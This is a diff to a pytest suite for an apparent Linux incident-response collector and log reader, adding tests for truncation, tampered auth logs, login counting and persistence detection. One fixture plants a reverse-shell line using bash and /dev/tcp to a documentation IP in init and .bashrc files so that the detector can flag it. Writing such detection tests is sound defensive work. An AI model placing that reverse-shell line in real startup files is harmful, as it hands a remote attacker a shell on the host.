@@ -60,8 +60,8 @@ class TestTheScript:
         ran = set(re.findall(r"(?:^|[|;&({]|\$\(|\bthen|\bdo|\belse|\bif|\{)\s*([a-z][a-z0-9_]*)\b(?!=|\))", body, re.M))
         ours = {"begin", "finish", "lines", "clean", "coded", "one_file", "each_file"}
         words = {"if", "then", "else", "elif", "fi", "for", "do", "done", "while", "case", "esac", "in", "unset", "export", "exec", "exit", "echo", "printf", "read", "command", "return", "continue", "sh"}
-        words |= {"stat", "exe", "cmd", "uid", "env", "sockets", "s", "there", "other", "n", "print", "whole", "main", "running", "journal", "newest", "newest_journal", "home", "homes", "names", "through"}         # what a line of the stream begins with
-        assert ran - ours - words <= {"awk", "base64", "cut", "date", "find", "getconf", "id", "journalctl", "ls", "od", "head", "readlink", "sed", "sort", "tail", "tr", "uname", "wc", "cat"}, ran - ours - words
+        words |= {"stat", "exe", "cmd", "uid", "env", "sockets", "s", "there", "other", "n", "print", "whole", "main", "running", "journal", "newest", "newest_journal", "home", "homes", "names", "through", "files_at_home", "older_logs", "next", "found", "limit", "more"}         # what a line of the stream begins with
+        assert ran - ours - words <= {"awk", "base64", "cut", "date", "find", "getconf", "id", "journalctl", "ls", "od", "head", "readlink", "sed", "sort", "tail", "tr", "uname", "wc", "cat", "grep"}, ran - ours - words
 
     @pytest.mark.parametrize("shell", SHELLS or [pytest.param("", marks=pytest.mark.skip)])
     def test_every_shell_reads_it(self, shell):
@@ -152,7 +152,7 @@ class TestWhatAnAccountCanPlant:
         (Path(str(bad) + str(secret))).write_text("x")
         (j / ".config/systemd/user/good.service").write_text("[Service]\nExecStart=/bin/true\n")
         out = self.run(f"home {j} | each_file home", *((shell, "sh") if shell == "busybox" else (shell,)))
-        assert out.count("S text live:odd") == 1 and "good.service" in out and "key.service" not in out and base64.b64encode(b"MUST NOT").decode()[:8] not in out
+        assert re.findall(r"^S text live:odd\n\|(\d+)$", out, re.M) == ["1"] and "good.service" in out and "key.service" not in out and base64.b64encode(b"MUST NOT").decode()[:8] not in out
 
     def test_links_and_second_names(self, j, tmp_path):
         other = tmp_path / "private"
@@ -166,6 +166,13 @@ class TestWhatAnAccountCanPlant:
         (j / ".config/systemd/user/app.env").write_text("TOKEN=abc")
         out = self.run(f"home {j} | each_file home")
         assert out.count("E link ") == 2 and out.count("E denied it is a second name") == 1 and "E read" not in out and "app.env" not in out
+
+    def test_a_full_home_is_cut_and_that_is_said(self, j):
+        for n in range(130):
+            (j / f".config/systemd/user/u{n}.service").write_text("[Service]\n")
+        (j / ".config/systemd/user/a0.service").write_text("x" * 2_000_000)
+        out = self.run(f"home {j} | each_file home")
+        assert out.count("S base64 file:") == 100 and f"S text live:more\n|{j}\n" in out and "the newest 1048576 of 2000000 bytes" in out
 
     def test_places_that_are_never_read(self):
         out = self.run("printf '%s\\n' /etc/shadow /etc/shadow- /proc/kmsg /proc/1/environ /sys/x /dev/zero /home/../etc/shadow etc/passwd /etc/hostname | each_file")
@@ -239,7 +246,7 @@ class TestTheReader:
         assert [i["kind"] for i in h["leads"]] == ["history switched off"] and any("/var/log/btmp: it may not be read" in n for n in h["notes"]) and any("/var/log/wtmp is a link to" in n for n in h["notes"])
 
     def test_what_was_refused_is_said(self, tmp_path):
-        h = host(tmp_path, ("live:processes", "partial", "12 process(es) did not show their program", process(10, "?")), ("live:end", "read", "", "older_logs 7"), ("live:odd", "read", "", ""), ("live:odd", "read", "", ""))
+        h = host(tmp_path, ("live:processes", "partial", "12 process(es) did not show their program", process(10, "?")), ("live:end", "read", "", "older_logs 7"), ("live:odd", "read", "", "1"), ("live:odd", "read", "", "1"))
         said = " ".join(h["notes"])
         assert "12 process(es) did not show" in said and "2 file(s) with a line break" in said and "7 older log file(s)" in said and not h["leads"]
 
@@ -275,7 +282,28 @@ class TestTheReader:
             p = stream(tmp_path, HOST, ("file:/etc/timezone", "read", "", "Europe/Berlin"), ("live:journal", "read", "", new), ("file:/var/log/auth.log", "read", "", old.encode()))
             h, = linux.load(p, year=year)
             assert sum(x["count"] for x in h["rejected"]) == 6 and sorted((x["ip"], x["count"]) for x in h["logins"]) == [("203.0.113.77", 1), ("203.0.113.9", 1)], year
-            assert "guessed login" not in {i["kind"] for i in h["leads"]} and len(h["changes"]) == 1 and h["command_count"] == 1
+            assert "guessed login" not in {i["kind"] for i in h["leads"]} and all(x["times"] for x in h["logins"]) and len(h["changes"]) == 1 and h["command_count"] == 1
+
+    def test_a_login_that_somebody_took_out_of_the_text_log(self, tmp_path):
+        line = "2026-05-{} web-9 sshd[7]: Accepted password for root from 203.0.113.9 port 40 ssh2"
+        old, new = "\n".join(line.format(t + "+00:00") for t in ("01T09:00:00", "03T09:00:00")), "\n".join(line.format(t + "+0000") for t in ("01T09:00:01", "02T09:00:00", "03T09:00:00", "04T09:00:00"))
+        lead, = [i for i in host(tmp_path, ("live:journal", "read", "", new), ("file:/var/log/auth.log", "read", "", old.encode()))["leads"] if i["kind"] == "missing in a log"]
+        assert lead["statement"].startswith("1 login(s)") and lead["ts"] == "2026-05-02T09:00:00Z" and "journal line 2" in lead["evidence"][0]
+        assert not host(tmp_path, ("live:journal", "read", "", old.replace("+00:00", "+0000")), ("file:/var/log/auth.log", "read", "", old.encode()))["leads"]
+
+    def test_rejected_logins_of_two_days_are_two(self, tmp_path):
+        many = lambda day, z: "\n".join(f"2026-05-{day}T10:00:0{n}{z} web-9 sshd[7]: Failed password for root from 203.0.113.9 port 40 ssh2" for n in range(9))        # noqa: E731
+        h = host(tmp_path, ("live:journal", "read", "", many(20, "+0000")), ("file:/var/log/auth.log", "read", "", many(10, "+00:00").encode()))
+        assert sum(x["count"] for x in h["rejected"]) == 18
+
+    def test_paths_are_whole(self, tmp_path):
+        bad = b"#!/bin/sh\nbash -i >& /dev/tcp/203.0.113.5/4 0>&1\n"
+        h = host(tmp_path, ("file:/etc/rc.d/init.d/x", "read", "", bad), ("file:/data/home/j/.bashrc", "read", "", bad), ("file:/usr/share/tomcat/.bashrc", "read", "", bad))
+        assert all(any(p + " " in i["statement"] and i["kind"] == "runs by itself" for i in h["leads"]) for p in ("/etc/rc.d/init.d/x", "/data/home/j/.bashrc", "/usr/share/tomcat/.bashrc"))
+
+    def test_too_many_parts(self, tmp_path, monkeypatch):
+        monkeypatch.setattr(linuxlive, "MAX_SECTIONS", 3)
+        assert any("more than 3 parts" in n for n in host(tmp_path, *[("live:tcp", "read", "", "")] * 5)["notes"])
 
     def test_every_source_that_is_not_whole_is_named(self, tmp_path):
         h = host(tmp_path, ("live:tcp", "absent", "", ""), ("live:journal", "absent", "there is no systemd journal here", ""), ("live:suid", "read", "the root file system", ""), ("live:tcp6", "absent", "", ""), ("live:modules", "denied", "", ""))
